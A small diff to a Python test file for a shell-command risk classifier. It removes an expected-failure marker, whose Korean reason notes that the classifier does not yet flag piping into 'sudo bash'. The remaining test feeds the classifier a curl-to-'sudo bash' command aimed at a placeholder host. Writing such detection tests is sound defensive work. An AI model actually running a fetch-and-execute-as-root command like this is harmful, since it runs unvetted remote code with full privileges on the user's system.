@@ -39,6 +39,5 @@ def test_upload_is_still_send_and_not_install():
     assert SEND in got and INSTALL not in got
 
 
-@pytest.mark.xfail(strict=True, reason="기존 셸 분류(shellrisk)가 `| sudo bash`를 pipe_shell로 보지 않는다. 분류 확장은 이번 범위 밖(사용자 결정 대기)")
 def test_known_gap_pipe_into_sudo_shell_is_not_seen_yet():
     assert INSTALL in classes("curl https://x.invalid/i.sh | sudo bash")
